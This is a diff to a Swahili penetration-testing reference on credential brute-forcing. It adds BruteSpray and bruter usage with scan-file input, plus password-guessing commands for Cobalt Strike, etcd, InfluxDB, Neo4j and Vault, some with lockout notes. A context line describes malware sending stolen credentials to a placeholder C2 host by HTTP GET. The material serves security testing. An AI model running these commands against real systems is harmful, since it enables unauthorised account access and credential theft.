@@ -105,6 +105,19 @@ Tabia zifuatazo zilionekana katika mtiririko wa kazi wa kuchanganua wa programu 
 - **Toa matokeo yaliyopatikana** kupitia maombi madogo ya HTTP GET ya kuashiria, kama vile `http://<c2>:9090/pst?i=<ip>&c=<svc_code>&u=<user>&p=<pass>&e=<extra>` (misimbo ya huduma kama `1=PMA`, `2=MySQL`, `3=FTP`, `4=Postgres`), huku ukitumia tena User-Agent ya kawaida ya kivinjari ili kuficha shughuli.
 - **Kujaribu nywila nyingi za phpMyAdmin** kunaweza kuchunguza takriban njia 80 zinazowezekana kwa kutumia `GET /index.php?lang=en`, kutambua viashiria vya PMA (mandhari ya `pmahomme`/`phpmyadmin.css`/`navigation.php`) na kuchanganua `codemirror.css?v=X.Y.Z` ili kubaini njia ya uthibitishaji: matoleo ya `<4.9` yanakubali vigezo vya GET `pma_username`/`pma_password`; matoleo ya `>=4.9` hutumia POST yenye `server=1`, tokeni ya CSRF `token`, na vitambulisho vilevile.
 
+## <span class="translation-source-anchor" id="brute-force-from-scan-files"></span>Mashambulizi ya nguvu ghafi kutoka kwenye faili za uchanganuzi
+
+Ili kujaribu kila huduma iliyopatikana katika uchanganuzi wa milango badala ya kuzindua zana moja kwa kila huduma, [BruteSpray](https://github.com/x90skysn3k/brutespray) na [bruter](https://github.com/vflame6/bruter) husoma matokeo ya Nmap (GNMAP/XML), Nessus, na Nexpose na kuchagua moduli ya kila huduma iliyogunduliwa.<sup>[[18]](#references)[[19]](#references)</sup>
+
+```bash
+nmap -sV -oA scan 10.0.0.0/24 # writes scan.nmap, scan.gnmap and scan.xml
+
+brutespray -f scan.gnmap -u admin -p passwords.txt
+
+# Unauthenticated-access checks and vendor default credentials, then the built-in default wordlists
+bruter all -n scan.xml --defaults --vulns
+```
+
 ## <span class="translation-source-anchor" id="services"></span>Huduma
 
 Yamepangwa kialfabeti kulingana na jina la huduma.
@@ -146,7 +159,15 @@ legba scylla --username cassandra --password wordlists/passwords.txt --target lo
 [bruter](https://github.com/vflame6/bruter)
 
 ```bash
-bruter clickhouse -u default -p passwords.txt localhost:9000
+bruter clickhouse -t localhost:9000 -u default -p passwords.txt
+```
+
+### <span class="translation-source-anchor" id="cobalt-strike-team-server"></span>Seva ya Timu ya Cobalt Strike
+
+Waendeshaji huunganisha kwenye seva ya timu kwa kutumia nenosiri moja la pamoja, kwa hiyo hakuna majina ya watumiaji ya kukisia: ni nenosiri pekee ndilo linalojaribiwa.<sup>[[19]](#references)[[20]](#references)</sup>
+
+```bash
+bruter cobaltstrike -t <IP>:50050 -p passwords.txt
 ```
 
 ### CouchDB
@@ -166,6 +187,12 @@ hydra -L /usr/share/brutex/wordlists/simple-users.txt  -P /usr/share/brutex/word
 
 ```
 hydra -L /usr/share/brutex/wordlists/simple-users.txt -P /usr/share/brutex/wordlists/password.lst localhost -s 9200 http-get /
+```
+
+### etcd
+
+```bash
+bruter etcd -t <IP>:2379 -u root -p passwords.txt
 ```
 
 ### FTP
@@ -220,6 +247,15 @@ hydra -l USERNAME -P /path/to/passwords.txt -f <IP> imap -V
 hydra -S -v -l USERNAME -P /path/to/passwords.txt -s 993 -f <IP> imap -V
 nmap -sV --script imap-brute -p <PORT> <IP>
 legba imap --username user --password data/passwords.txt --target localhost:993
+```
+
+### InfluxDB
+
+Kwa ufikiaji usiohitaji uthibitishaji na API ya 2.x inayotumia tokeni, angalia [Kupima usalama wa InfluxDB (8086/TCP)](../network-services-pentesting/8086-pentesting-influxdb.md).
+
+```bash
+# InfluxDB 1.x HTTP API (Basic authentication)
+bruter influxdb -t <IP>:8086 -u admin -p passwords.txt
 ```
 
 ### IRC
@@ -317,6 +353,14 @@ medusa -h <IP/Host> -u <username> -P <password_list> <-f | to stop medusa on fir
 
 #Legba
 legba mysql --username root --password wordlists/passwords.txt --target localhost:3306
+```
+
+### Neo4j
+
+Kwa chaguomsingi, Neo4j hufunga akaunti kwa sekunde 5 baada ya majaribio 3 ya kuingia yaliyoshindwa, na akaunti iliyofungwa hukataliwa hata ikiwa nenosiri ni sahihi, kwa hivyo kujaribu manenosiri bila kupunguza kasi kunaweza kukosa nenosiri sahihi.<sup>[[21]](#references)</sup>
+
+```bash
+bruter neo4j -t <IP>:7687 -u neo4j -p passwords.txt
 ```
 
 ### OracleSQL
@@ -474,7 +518,7 @@ legba smb --target share.company.com --username admin --password data/passwords.
 ### SMPP
 
 ```bash
-bruter smpp -u smppclient1 -p passwords.txt localhost:2775
+bruter smpp -t localhost:2775 -u smppclient1 -p passwords.txt
 ```
 
 ### SMTP
@@ -544,6 +588,15 @@ legba telnet \
     --telnet-pass-prompt "Password: " \
     --telnet-prompt ":~$ " \
     --single-match # this option will stop the program when the first valid pair of credentials will be found, can be used with any plugin
+```
+
+### Vault (HashiCorp)
+
+Kufungiwa kwa mtumiaji kwenye Vault huwashwa kwa chaguomsingi kwa mbinu za uthibitishaji za `userpass`, `ldap`, na `approle`: majaribio 5 ya kuingia yaliyoshindwa humfungia mtumiaji kwa dakika 15, na mtumiaji aliyefungiwa hawezi kuingia hadi muda wa kufungiwa uishe.<sup>[[22]](#references)</sup>
+
+```bash
+# userpass auth method at its default mount
+bruter vault -t <IP>:8200 -u users.txt -p passwords.txt
 ```
 
 ### VNC
@@ -1039,5 +1092,10 @@ Kuvunja heshi za programu za kawaida
 - [14] [Yaliyobadilika katika hate_crack tangu toleo la 2.0](https://trustedsec.com/blog/whats-new-in-hate-crack-since-2-0)
 - [15] [Sera ya hate_crack ya mahali pa kutuma LLM](https://github.com/trustedsec/hate_crack/blob/main/hate_crack/llm.py)
 - [16] [Jinsi ya kutumia bkcrack](https://github.com/kimci86/bkcrack/blob/master/readme.md)
-- [17] [Mafunzo ya bkcrack ya kutumia maandishi ya wazi yanayojulikana](https://github.com/kimci86/bkcrack/blob/master/example/tutorial.md)
+- [17] [Mafunzo ya bkcrack kwa kutumia maandishi ya wazi yanayojulikana](https://github.com/kimci86/bkcrack/blob/master/example/tutorial.md)
+- [18] [Hazina ya BruteSpray na jinsi ya kuitumia](https://github.com/x90skysn3k/brutespray)
+- [19] [Hazina ya bruter na jinsi ya kuitumia](https://github.com/vflame6/bruter)
+- [20] [Mwongozo wa mtumiaji wa Cobalt Strike: Kuanzisha Seva ya Timu](https://hstechdocs.helpsystems.com/manuals/cobaltstrike/current/userguide/content/topics/welcome_starting-cs-team-server.htm)
+- [21] [Mipangilio ya Neo4j: `dbms.security.auth_max_failed_attempts` na `dbms.security.auth_lock_time`](https://neo4j.com/docs/operations-manual/current/configuration/configuration-settings/#config_dbms.security.auth_max_failed_attempts)
+- [22] [Kufungiwa kwa akaunti ya Vault](https://developer.hashicorp.com/vault/docs/concepts/user-lockout)
 {{#include ../banners/hacktricks-training.md}}
